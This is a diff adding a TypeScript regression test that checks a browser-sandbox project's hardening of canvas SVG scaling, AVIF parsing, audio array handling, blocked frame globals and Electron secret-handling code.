+    // Untracked/revoked blob: URL (e.g. <picture>/<source srcset>) fails closed as SVG.
+    const srcsetRevoked = new MockImage();
+    srcsetRevoked._currentSrc = "blob:https://app.test/untracked-revoked#svgView(scale(1))";
+    assert.throws(
+      () => ctx.drawImage(srcsetRevoked, 0, 0, 1, 1, 0, 0, 1000, 1000),
+      /SVG magnification scale exceeds safety limit/i,
+      "untracked/revoked blob: URL must fail closed as SVG",
+    );
+
+    // 1c. createPattern must reject SVG HTMLImageElement sources (both data: and revoked blob:),
+    //     while allowing a raster PNG blob: URL selected via srcset even after revokeObjectURL().
+    assert.throws(() => ctx.createPattern(svgSpaceImg, "repeat"), /does not allow SVG image sources/i);
+    assert.throws(() => ctx.createPattern(svgBlobImg, "repeat"), /does not allow SVG image sources/i);
+    const pngBlob = new Blob([new Uint8Array([0x89, 0x50, 0x4e, 0x47, 0x0d, 0x0a, 0x1a, 0x0a, 0, 0, 0, 13, 0x49, 0x48, 0x44, 0x52, 0, 0, 0, 10, 0, 0, 0, 10, 8, 2, 0, 0, 0, 0, 0, 0, 0])], { type: "image/png" });
+    const pngBlobUrl = URL.createObjectURL(pngBlob);
+    const pngSrcsetImg = new MockImage();
+    pngSrcsetImg.srcset = pngBlobUrl + " 1x";
+    URL.revokeObjectURL(pngBlobUrl);
+    assert.deepEqual(ctx.createPattern(pngSrcsetImg, "repeat"), { tag: "pattern" }, "revoked raster PNG blob via srcset must remain usable in createPattern");
+    const svgSrcsetUrl = URL.createObjectURL(svgBlob);
+    const svgSrcsetImg = new MockImage();
+    svgSrcsetImg.srcset = svgSrcsetUrl + " 2x";
+    URL.revokeObjectURL(svgSrcsetUrl);
+    assert.throws(() => ctx.createPattern(svgSrcsetImg, "repeat"), /does not allow SVG image sources/i, "revoked SVG blob via srcset must remain rejected in createPattern");
+
+    // 1d. createImageBitmap(svgImg, ...) must enforce MAX_SVG_TRANSFORM_SCALE on 2-arg and 6-arg overloads.
+    assert.throws(
+      () => createImageBitmap(svgSpaceImg, { resizeWidth: 4096, resizeHeight: 4096 }),
+      /SVG magnification scale exceeds safety limit/i,
+      "2-arg createImageBitmap(svgImg, { resizeWidth: 4096 }) must reject >64x scale",
+    );
+    assert.throws(
+      () => createImageBitmap(svgBlobImg, 0, 0, 1, 1, { resizeWidth: 1000, resizeHeight: 1000 }),
+      /SVG magnification scale exceeds safety limit/i,
+      "6-arg createImageBitmap(svgImg, crop, { resizeWidth: 1000 }) must reject >64x scale",
+    );
+    await createImageBitmap(svgSpaceImg, { resizeWidth: 100, resizeHeight: 100 });
+    assert.equal(bitmapCalls, 1, "10x SVG createImageBitmap resize must remain allowed");
+
+    // 1e. setLineDash must seal clean array against tampered Array.prototype[Symbol.iterator].
+    const origArrIter = Array.prototype[Symbol.iterator];
+    Array.prototype[Symbol.iterator] = function* () { for (let i = 0; i < 500; i++) yield 1; };
+    try {
+      ctx.setLineDash({ [Symbol.iterator]: function* () { yield 2; yield 4; } });
+      assert.deepEqual(receivedDash, [2, 4], "setLineDash must seal array against tampered Array.prototype[Symbol.iterator]");
+    } finally {
+      Array.prototype[Symbol.iterator] = origArrIter;
+    }
+
+    console.log("PASS73_GFX_OK");
+  `;
+  const gfxRun = spawnSync(process.execPath, ["--input-type=module", "-e", gfxScript], { encoding: "utf8", timeout: 15000 });
+  assert.equal(gfxRun.status, 0, `Pass 73 graphics subprocess failed:\n${gfxRun.stderr}`);
+  assert.equal(gfxRun.stdout.trim(), "PASS73_GFX_OK");
+
+  // 2. Fragmented AVIF (`moof`/`mvex`/`traf`/`trun`) boxes must be rejected fail-closed.
+  const makeIsoBox = (type: string, body: Uint8Array): Uint8Array => {
+    const out = new Uint8Array(8 + body.length);
+    const dv = new DataView(out.buffer);
+    dv.setUint32(0, out.length, false);
+    for (let i = 0; i < 4; i++) out[4 + i] = type.charCodeAt(i);
+    out.set(body, 8);
+    return out;
+  };
+  const concatBytes = (...parts: Uint8Array[]): Uint8Array => {
+    const len = parts.reduce((acc, p) => acc + p.length, 0);
+    const out = new Uint8Array(len);
+    let off = 0;
+    for (const p of parts) {
+      out.set(p, off);
+      off += p.length;
+    }
+    return out;
+  };
+  const avisFtypBody = new Uint8Array(16);
+  avisFtypBody.set(Buffer.from("avis"), 0);
+  avisFtypBody.set(Buffer.from("msf1"), 8);
+  avisFtypBody.set(Buffer.from("avif"), 12);
+  const ftypBox = makeIsoBox("ftyp", avisFtypBody);
+  for (const fragBox of ["moof", "mvex", "traf", "trun"]) {
+    const avifBytes = concatBytes(ftypBox, makeIsoBox(fragBox, new Uint8Array(8)));
+    const inspected = inspectEncodedImageDimensions(avifBytes);
+    assert.equal(inspected.ok, false, `fragmented AVIF containing ${fragBox} must fail closed`);
+  }
+
+  // 3. Audio: sanitizeFloat32Sequence, sanitizeDoubleSequence, and sanitizeOutputChannelCount seal returned sequences.
+  const audioScript = `
+    import assert from "node:assert/strict";
+    import { installAudioAllocationGuards } from ${JSON.stringify(audioUrl)};
+
+    let seenCurve = null;
+    let seenIir = null;
+    let seenWorkletOutCh = null;
+    class MockAudioParam {
+      setValueCurveAtTime(vals) { seenCurve = Array.from(vals); }
+    }
+    class MockBaseAudioContext {
+      get sampleRate() { return 48000; }
+      createIIRFilter(ff, fb) { seenIir = [Array.from(ff), Array.from(fb)]; return {}; }
+    }
+    class MockAudioWorkletNode {
+      constructor(_ctx, _name, opts) { seenWorkletOutCh = Array.from(opts.outputChannelCount); }
+    }
+    globalThis.AudioParam = MockAudioParam;
+    globalThis.BaseAudioContext = MockBaseAudioContext;
+    globalThis.AudioWorkletNode = MockAudioWorkletNode;
+
+    installAudioAllocationGuards();
+
+    const taProto = Object.getPrototypeOf(Float32Array.prototype);
+    const origTaIter = taProto[Symbol.iterator];
+    const origArrIter = Array.prototype[Symbol.iterator];
+    taProto[Symbol.iterator] = function* () { for (let i = 0; i < 500; i++) yield 9; };
+    Array.prototype[Symbol.iterator] = function* () { for (let i = 0; i < 500; i++) yield 32; };
+    try {
+      const p = new MockAudioParam();
+      p.setValueCurveAtTime({ [Symbol.iterator]: function* () { yield 0.25; yield 0.75; } }, 0, 1);
+      assert.deepEqual(seenCurve, [0.25, 0.75], "setValueCurveAtTime must seal Float32Array against tampered TypedArray iterator");
+
+      const ctx = new MockBaseAudioContext();
+      ctx.createIIRFilter(
+        { [Symbol.iterator]: function* () { yield 1; } },
+        { [Symbol.iterator]: function* () { yield 1; yield 0.5; } },
+      );
+      assert.deepEqual(seenIir, [[1], [1, 0.5]], "createIIRFilter must seal Float64Array against tampered TypedArray iterator");
+
+      new AudioWorkletNode(ctx, "test-proc", {
+        outputChannelCount: { [Symbol.iterator]: function* () { yield 2; } },
+      });
+      assert.deepEqual(seenWorkletOutCh, [2], "AudioWorkletNode outputChannelCount must seal array against tampered Array iterator");
+    } finally {
+      taProto[Symbol.iterator] = origTaIter;
+      Array.prototype[Symbol.iterator] = origArrIter;
+    }
+
+    console.log("PASS73_AUDIO_OK");
+  `;
+  const audioRun = spawnSync(process.execPath, ["--input-type=module", "-e", audioScript], { encoding: "utf8", timeout: 15000 });
+  assert.equal(audioRun.status, 0, `Pass 73 audio subprocess failed:\n${audioRun.stderr}`);
+  assert.equal(audioRun.stdout.trim(), "PASS73_AUDIO_OK");
+
+  // 4. Frame sandbox: WebNN/AI/shape-detection globals, Performance.measureUserAgentSpecificMemory lockdown,
+  //    and performance.setResourceTimingBufferSize(250) reset on epoch reset.
+  for (const g of [
+    "FaceDetector",
+    "TextDetector",
+    "ImageCapture",
+    "getDigitalGoodsService",
+    "ML",
+    "MLContext",
+    "MLGraphBuilder",
+    "MLTensor",
+    "ai",
+    "LanguageModel",
+    "Translator",
+    "Summarizer",
+    "Writer",
+    "Rewriter",
+    "LanguageDetector",
+    "Proofreader",
+  ]) {
+    assert.ok(DEFAULT_BLOCKED_GLOBALS.includes(g), `DEFAULT_BLOCKED_GLOBALS must include ${g}`);
+  }
+  for (const navProp of ["ml", "ai", "subApps"]) {
+    assert.ok(BLOCKED_NAVIGATOR_GETTERS.includes(navProp), `BLOCKED_NAVIGATOR_GETTERS must include ${navProp}`);
+  }
+  const frameScript = `
+    import assert from "node:assert/strict";
+    import { installUntrustedFrameSandbox, installScopedEventListeners } from ${JSON.stringify(frameUrl)};
+
+    let lastBufSize = 250;
+    class MockPerformance {
+      clearMarks() {}
+      clearMeasures() {}
+      clearResourceTimings() {}
+      setResourceTimingBufferSize(n) { lastBufSize = n; }
+      measureUserAgentSpecificMemory() { return Promise.resolve({}); }
+    }
+    const perf = new MockPerformance();
+    globalThis.Performance = MockPerformance;
+    Object.defineProperty(globalThis, "performance", { value: perf, configurable: true, writable: true });
+
+    // Let Node 22's lazy undici llhttp WebAssembly initialization settle before
+    // installUntrustedFrameSandbox() deletes globalThis.WebAssembly.
+    if (typeof fetch === "function") {
+      try { await fetch("http://127.0.0.1:1", { signal: AbortSignal.timeout(50) }); } catch {}
+    }
+    await new Promise((r) => setTimeout(r, 50));
+
+    installUntrustedFrameSandbox({ label: "test frame" });
+    assert.throws(() => perf.measureUserAgentSpecificMemory(), /disabled/i);
+
+    const scoped = installScopedEventListeners({ label: "test frame" });
+    perf.setResourceTimingBufferSize(0);
+    assert.equal(lastBufSize, 0);
+    scoped.resetEpoch();
+    assert.equal(lastBufSize, 250, "resetEpoch() must restore performance resource timing buffer size to 250");
+    console.log("PASS73_FRAME_OK");
+  `;
+  const frameRun = spawnSync(process.execPath, ["--input-type=module", "-e", frameScript], { encoding: "utf8", timeout: 15000 });
+  assert.equal(frameRun.status, 0, `Pass 73 frame subprocess failed:\n${frameRun.stderr}`);
+  assert.equal(frameRun.stdout.trim(), "PASS73_FRAME_OK");
+
+  // 5. CLI browser.ts parity: assertSafeCliStyleCss emits space on comment stripping & disables measureUserAgentSpecificMemory.
+  const cliBrowserSrc = readFileSync(resolve(process.cwd(), "cli/browser.ts"), "utf8");
+  assert.match(cliBrowserSrc, /measureUserAgentSpecificMemory/);
+  assert.match(cliBrowserSrc, /if \(i > seg\) out \+= _reflectApply\(_slice, lower, \[seg, i\]\);\s*out \+= " ";/);
+
+  // 6. Electron Ditto: fail-closed origin metadata when hasRawSecretEntry is true, pinned loginGeneration/session
+  //    across createEndpoint/useEndpoint/deviceLogin, and assertPackagedQaDittoAllowed router-port check.
+  const dittoSrc = readFileSync(resolve(process.cwd(), "electron/ditto.ts"), "utf8");
+  assert.match(dittoSrc, /import \{ getSecret, hasRawSecretEntry, updateSecrets \} from "\.\/secrets";/);
+  assert.match(dittoSrc, /function readBoundOriginSecret\(key: string, legacyDefault: string\): string \| null/);
+  assert.match(dittoSrc, /if \(hasRawSecretEntry\(key\)\) return null;/);
+  assert.match(dittoSrc, /endpointApiOriginUnreadable = endpointApiOrigin === undefined && hasRawSecretEntry\(SECRET_ENDPOINT_API_ORIGIN\);/);
+  assert.match(dittoSrc, /endpointRouterOriginUnreadable =\s*endpointRouterOrigin === undefined && hasRawSecretEntry\(SECRET_ENDPOINT_ROUTER_ORIGIN\);/);
+  assert.match(dittoSrc, /if \(!session\.endpointKey \|\| session\.endpointRouterOriginUnreadable\) return false;/);
+  assert.match(dittoSrc, /if \(session\.endpointKey && !session\.endpointRouterOriginUnreadable\)/);
+  assert.match(dittoSrc, /\/api\/v2\/mcp\/device-code"[\s\S]*?\}\);\s*if \(generation !== loginGeneration\) throw new Error\("login was cancelled"\);/);
+
+  const createBlock = dittoSrc.slice(dittoSrc.indexOf("export async function createEndpoint"), dittoSrc.indexOf("export async function useEndpoint"));
+  assert.match(createBlock, /const generation = loginGeneration;/);
+  assert.match(createBlock, /await fetchEndpointRecords\(session\)/);
+  assert.match(createBlock, /method: "POST",\s*session,/);
+  assert.match(createBlock, /if \(generation !== loginGeneration\) throw new Error\("signed out while provisioning endpoint"\);/);
+  assert.match(createBlock, /await mintKey\(endpoint, session, generation\);/);
+
+  const useBlock = dittoSrc.slice(dittoSrc.indexOf("export async function useEndpoint"));
+  assert.match(useBlock, /const generation = loginGeneration;/);
+  assert.match(useBlock, /await fetchEndpointRecords\(session\)/);
+  assert.match(useBlock, /if \(generation !== loginGeneration\) throw new Error\("signed out while provisioning endpoint"\);/);
+  assert.match(useBlock, /await mintKey\(endpoint, session, generation\);/);
+
+  const mainSrc = readFileSync(resolve(process.cwd(), "electron/main.ts"), "utf8");
+  assert.match(mainSrc, /\(opts\.requireRouter !== false && isBlockedLoopbackPortUrl\(routerBase, blockedPorts\)\)/);
 });
